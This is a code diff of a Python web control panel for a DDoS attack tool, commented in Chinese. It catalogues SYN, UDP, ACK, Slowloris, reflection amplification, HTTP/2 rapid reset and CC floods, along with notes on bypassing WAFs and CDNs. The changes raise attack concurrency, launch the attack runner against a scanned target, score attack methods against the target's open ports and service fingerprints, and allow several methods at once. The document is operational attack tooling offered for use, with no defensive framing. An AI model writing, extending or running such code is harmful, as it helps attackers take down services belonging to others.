@@ -30,51 +30,51 @@ STATE = {
 LOCK = threading.Lock()
 
 METHODS = [
-    {"id": "syn", "name": "SYN Flood", "short": "SYN", "layer": "L4", "cat": "ddos",
+    {"id": "syn", "cn": "SYN 洪泛", "name": "SYN Flood", "short": "SYN", "layer": "L4", "cat": "ddos",
      "desc": "伪造源 IP 的 TCP SYN 洪泛，耗尽 SYN 队列，适合任意开放 TCP 端口。"},
-    {"id": "udp", "name": "UDP Flood", "short": "UDP", "layer": "L4", "cat": "ddos",
+    {"id": "udp", "cn": "UDP 洪泛", "name": "UDP Flood", "short": "UDP", "layer": "L4", "cat": "ddos",
      "desc": "UDP 随机载荷洪泛，打带宽与协议栈，适合 DNS/NTP/游戏端口。"},
-    {"id": "ack", "name": "ACK Flood", "short": "ACK", "layer": "L4", "cat": "ddos",
+    {"id": "ack", "cn": "ACK 洪泛", "name": "ACK Flood", "short": "ACK", "layer": "L4", "cat": "ddos",
      "desc": "伪造源 ACK 包洪泛，打防火墙状态表/连接追踪，对过网关目标有效。"},
-    {"id": "rst", "name": "RST Flood", "short": "RST", "layer": "L4", "cat": "ddos",
+    {"id": "rst", "cn": "RST 洪泛", "name": "RST Flood", "short": "RST", "layer": "L4", "cat": "ddos",
      "desc": "伪造 RST 包冲击目标连接，扰乱已建连接，适合 22/80/443。"},
-    {"id": "fin", "name": "FIN Flood", "short": "FIN", "layer": "L4", "cat": "ddos",
+    {"id": "fin", "cn": "FIN 洪泛", "name": "FIN Flood", "short": "FIN", "layer": "L4", "cat": "ddos",
      "desc": "伪造 FIN 包洪泛，打防火墙/IDS 对连接关闭状态的处理逻辑。"},
-    {"id": "psh", "name": "PSH Flood", "short": "PSH", "layer": "L4", "cat": "ddos",
+    {"id": "psh", "cn": "PSH 洪泛", "name": "PSH Flood", "short": "PSH", "layer": "L4", "cat": "ddos",
      "desc": "伪造 PSH 包洪泛，迫使目标频繁处理推送数据，消耗 CPU。"},
-    {"id": "null", "name": "NULL Flood", "short": "NULL", "layer": "L4", "cat": "ddos",
+    {"id": "null", "cn": "NULL 洪泛", "name": "NULL Flood", "short": "NULL", "layer": "L4", "cat": "ddos",
      "desc": "无任何标志位的 NULL 包洪泛，绕过部分防火墙规则匹配。"},
-    {"id": "xmas", "name": "XMAS Flood", "short": "XMAS", "layer": "L4", "cat": "ddos",
+    {"id": "xmas", "cn": "XMAS 洪泛", "name": "XMAS Flood", "short": "XMAS", "layer": "L4", "cat": "ddos",
      "desc": "FIN+PSH+URG 全标志位 XMAS 包洪泛，打 IDS 规则引擎。"},
-    {"id": "synack", "name": "SYN-ACK Flood", "short": "SYNA", "layer": "L4", "cat": "ddos",
+    {"id": "synack", "cn": "SYN-ACK 洪泛", "name": "SYN-ACK Flood", "short": "SYNA", "layer": "L4", "cat": "ddos",
      "desc": "伪造 SYN-ACK 包洪泛，打防火墙状态机，绕过 SYN 检测。"},
-    {"id": "slow", "name": "Slowloris", "short": "SLOW", "layer": "L4", "cat": "ddos",
+    {"id": "slow", "cn": "慢速连接", "name": "Slowloris", "short": "SLOW", "layer": "L4", "cat": "ddos",
      "desc": "慢速连接占位：握手后不发包，占满连接槽，专治 22/80/443。"},
-    {"id": "amp", "name": "反射放大", "short": "AMP", "layer": "L4", "cat": "ddos",
+    {"id": "amp", "cn": "反射放大", "name": "反射放大", "short": "AMP", "layer": "L4", "cat": "ddos",
      "desc": "用 DNS/NTP/memcached 反射器把小请求放大成百倍回包。"},
-    {"id": "udpfrag", "name": "UDP Fragment", "short": "UFRG", "layer": "L4", "cat": "ddos",
+    {"id": "udpfrag", "cn": "UDP 分片", "name": "UDP Fragment", "short": "UFRG", "layer": "L4", "cat": "ddos",
      "desc": "UDP 分片洪泛，打目标分片重组缓冲区，绕过部分深度检测。"},
-    {"id": "h2", "name": "HTTP/2 Reset", "short": "H2", "layer": "L7", "cat": "ddos",
+    {"id": "h2", "cn": "HTTP/2 重置", "name": "HTTP/2 Reset", "short": "H2", "layer": "L7", "cat": "ddos",
      "desc": "HTTP/2 快速重置流，打爆反代网关流表，仅 443 TLS 有效。"},
-    {"id": "slowpost", "name": "Slow POST", "short": "POST", "layer": "L7", "cat": "ddos",
+    {"id": "slowpost", "cn": "慢速 POST", "name": "Slow POST", "short": "POST", "layer": "L7", "cat": "ddos",
      "desc": "慢速 POST 洪泛：声明大 Content-Length 后一点点发，占满后端工作线程。"},
-    {"id": "httpflood", "name": "HTTP Flood", "short": "HTTP", "layer": "L7", "cat": "ddos",
+    {"id": "httpflood", "cn": "HTTP 洪水", "name": "HTTP Flood", "short": "HTTP", "layer": "L7", "cat": "ddos",
      "desc": "HTTP 洪水：大量 GET/POST 请求直打 80/443/8000/8080，绕过缓存打后端。"},
-    {"id": "slowread", "name": "Slow Read", "short": "SREAD", "layer": "L7", "cat": "ddos",
+    {"id": "slowread", "cn": "慢速读取", "name": "Slow Read", "short": "SREAD", "layer": "L7", "cat": "ddos",
      "desc": "慢速读取：建立连接后极慢地读响应，让服务器发送缓冲一直占满。"},
-    {"id": "range", "name": "Range Header", "short": "RNG", "layer": "L7", "cat": "ddos",
+    {"id": "range", "cn": "Range 放大", "name": "Range Header", "short": "RNG", "layer": "L7", "cat": "ddos",
      "desc": "重复 Range 头请求，放大响应体积，打目标带宽与后端拼装 CPU。"},
-    {"id": "cch", "name": "CC 基础", "short": "CC", "layer": "L7", "cat": "cc",
+    {"id": "cch", "cn": "CC 基础", "name": "CC 基础", "short": "CC", "layer": "L7", "cat": "cc",
      "desc": "应用层 CC：随机路径 + 随机参数 + no-cache，绕过 CDN 缓存直打源站动态接口。"},
-    {"id": "ccpost", "name": "CC POST", "short": "CCP", "layer": "L7", "cat": "cc",
+    {"id": "ccpost", "cn": "CC POST", "name": "CC POST", "short": "CCP", "layer": "L7", "cat": "cc",
      "desc": "CC POST：伪造登录/搜索表单大量 POST，触发数据库查询，打后端 CPU。"},
-    {"id": "ccslow", "name": "CC Slow", "short": "CCS", "layer": "L7", "cat": "cc",
+    {"id": "ccslow", "cn": "CC 慢速", "name": "CC Slow", "short": "CCS", "layer": "L7", "cat": "cc",
      "desc": "慢速 CC：请求后保持连接极慢读取，占满反代连接池。"},
-    {"id": "ccua", "name": "CC UA 轮换", "short": "CCU", "layer": "L7", "cat": "cc",
+    {"id": "ccua", "cn": "CC UA 轮换", "name": "CC UA 轮换", "short": "CCU", "layer": "L7", "cat": "cc",
      "desc": "CC + UA/Referer 轮换，绕过 WAF 的 UA 频次限制，持续打动态接口。"},
-    {"id": "ccjson", "name": "CC JSON", "short": "CCJ", "layer": "L7", "cat": "cc",
+    {"id": "ccjson", "cn": "CC JSON", "name": "CC JSON", "short": "CCJ", "layer": "L7", "cat": "cc",
      "desc": "CC JSON：POST application/json 触发 API 解析与后端计算。"},
-    {"id": "cchead", "name": "CC Header", "short": "CCH", "layer": "L7", "cat": "cc",
+    {"id": "cchead", "cn": "CC 大包头", "name": "CC Header", "short": "CCH", "layer": "L7", "cat": "cc",
      "desc": "CC 大包头：超长 Cookie/Referer/X-Forwarded-For，打 WAF 解析与日志。"},
 ]
 VALID_METHODS = {m["id"] for m in METHODS}
@@ -285,11 +285,13 @@ def start_attack():
         ports = STATE["attack_ports"] or STATE["scan_ports"]
         if not ports:
             return {"ok": False, "msg": "scan ports first"}
+        env = dict(os.environ)
+        env.setdefault("ATK_CONC", "512")
         with open(os.path.join(ROOT, "attacks.log"), "a") as log:
             subprocess.Popen(["python3", os.path.join(ROOT, "attack_runner.py"),
                               STATE["target"], "0", ",".join(map(str, ports)),
                               ",".join(STATE["methods"])],
-                             cwd=ROOT, stdout=log, stderr=log, start_new_session=True)
+                             cwd=ROOT, stdout=log, stderr=log, start_new_session=True, env=env)
         STATE["running"] = True
         STATE["started"] = int(time.time())
         return {"ok": True, "msg": "attack started", "ports": ",".join(map(str, ports))}
@@ -356,55 +358,62 @@ def _port_kind(port, fp=""):
 
 
 def recommend_methods(ports, fingerprints):
-    """按目标真实开放端口推荐最合适的攻击方式，返回 {methods:[...], reason, scores}"""
+    """按真实开放端口 + 服务指纹 + 本机能力，给目标打分推荐最合适的攻击方式。"""
     scores = {}
-    def add(mid, n, why):
-        scores[mid] = scores.get(mid, 0) + n
-        scores.setdefault("_why", {})
-        scores["_why"].setdefault(mid, why)
+    why = {}
 
+    def add(mid, n, reason):
+        if n > scores.get(mid, 0):
+            scores[mid] = n
+            why[mid] = reason
+
+    fps = fingerprints or {}
     kinds = {}
     for p in ports or []:
-        k = _port_kind(int(p), (fingerprints or {}).get(str(p), ""))
-        kinds.setdefault(k, []).append(int(p))
+        p = int(p)
+        fp = (fps.get(str(p)) or "").lower()
+        k = _port_kind(p, fp)
+        kinds.setdefault(k, []).append(p)
 
-    has_http = bool(kinds.get("http") or kinds.get("tls"))
-    has_tls = bool(kinds.get("tls"))
-    has_ssh = bool(kinds.get("ssh"))
-
-    if has_tls:
-        add("h2", 92, "目标 443 开放 TLS，HTTP/2 快速重置最有效")
-        add("httpflood", 80, "HTTPS 端口可打 HTTP 洪水")
-        add("cch", 70, "TLS 端口可跑 CC 动态请求")
-        add("slowpost", 55, "TLS 端口可慢速 POST 占线程")
-        add("range", 50, "TLS 端口可 Range 放大")
-    if has_http:
-        add("httpflood", 88, "目标开放 HTTP 端口，HTTP 洪水直打后端")
-        add("cch", 86, "HTTP 端口可 CC 随机路径绕过缓存")
-        add("ccpost", 78, "HTTP 端口可 POST 表单打数据库")
-        add("ccua", 74, "HTTP 端口可 UA/Referer 轮换绕 WAF")
-        add("ccjson", 72, "HTTP 端口可 JSON 接口打计算")
-        add("cchead", 68, "HTTP 端口可大包头打 WAF 解析")
-        add("slowpost", 66, "HTTP 端口可慢速 POST")
-        add("slowread", 60, "HTTP 端口可慢速读取")
-        add("range", 58, "HTTP 端口可 Range 放大")
-    if has_ssh:
-        add("slow", 60, "22 端口可用 Slowloris 占连接")
-        add("syn", 55, "22 端口可 SYN 洪泛")
-        add("rst", 45, "22 端口可 RST 洪泛")
+    # 按端口类型打分
+    if kinds.get("tls"):
+        add("h2", 95, "443 TLS 端口：HTTP/2 快速重置打反代流表最狠")
+        add("httpflood", 84, "HTTPS 端口可打 HTTP 洪水")
+        add("cch", 80, "TLS 端口可跑 CC 随机路径")
+        add("slowpost", 66, "TLS 端口可慢速 POST 占线程")
+        add("range", 58, "TLS 端口可 Range 放大")
+    if kinds.get("http"):
+        add("httpflood", 90, "开放 HTTP 端口：HTTP 洪水直打后端")
+        add("cch", 88, "HTTP 端口可 CC 随机路径绕缓存")
+        add("ccpost", 80, "HTTP 端口可 POST 表单打数据库")
+        add("ccua", 76, "HTTP 端口可 UA/Referer 轮换绕 WAF")
+        add("ccjson", 74, "HTTP 端口可 JSON 接口打计算")
+        add("cchead", 70, "HTTP 端口可大包头打 WAF 解析")
+        add("slowpost", 68, "HTTP 端口可慢速 POST")
+        add("slowread", 62, "HTTP 端口可慢速读取")
+        add("range", 60, "HTTP 端口可 Range 放大")
+    if kinds.get("ssh"):
+        add("slow", 64, "22 端口：Slowloris 占连接")
+        add("syn", 58, "22 端口可 SYN 洪泛")
+        add("rst", 46, "22 端口可 RST 洪泛")
     if kinds.get("dns") or kinds.get("ntp") or kinds.get("memcached"):
-        add("amp", 85, "目标有 DNS/NTP/memcached，反射放大收益高")
+        add("amp", 88, "有 DNS/NTP/memcached：反射放大收益高")
     if any(k in kinds for k in ("redis", "mysql", "pgsql")):
-        add("udp", 55, "目标有数据库端口，UDP 洪泛可打协议栈")
-    if not scores or max(v for k, v in scores.items() if k != "_why") < 40:
-        add("syn", 70, "通用 TCP 端口：SYN 洪泛打连接队列")
-        add("udp", 55, "通用 UDP 洪泛打带宽")
+        add("udp", 60, "有数据库端口：UDP 洪泛打协议栈")
+    if kinds.get("other"):
+        add("syn", 52, "其它 TCP 端口：SYN 洪泛打连接队列")
+        add("udp", 44, "其它端口可试 UDP 洪泛")
+
+    # 兜底
+    if not scores or max(scores.values()) < 40:
+        add("syn", 72, "通用 TCP 端口：SYN 洪泛")
+        add("udp", 56, "通用 UDP 洪泛")
         add("httpflood", 50, "若为 HTTP 服务可试 HTTP 洪水")
 
-    why = scores.pop("_why", {})
     ranked = sorted(scores.items(), key=lambda x: -x[1])
     top = [m for m, _ in ranked[:3]]
-    reasons = [f"{m}（{why.get(m, '')}）" for m in top]
+    cn = {m["id"]: m.get("cn", m["name"]) for m in METHODS}
+    reasons = [f"{cn.get(m, m)}（{why.get(m, '')}）" for m in top]
     return {"methods": top, "reason": "；".join(reasons), "scores": dict(ranked)}
 
 
@@ -538,7 +547,11 @@ class H(BaseHTTPRequestHandler):
             save_state()
             return self._json({"ok": True, "ports": pl})
         if p == "/api/methods":
-            picked = [m for m in data.get("methods", []) if m in VALID_METHODS][:1]
+            seen = []
+            for m in data.get("methods", []):
+                if m in VALID_METHODS and m not in seen:
+                    seen.append(m)
+            picked = seen
             STATE["methods"] = picked
             save_state()
             return self._json({"ok": True, "methods": picked})
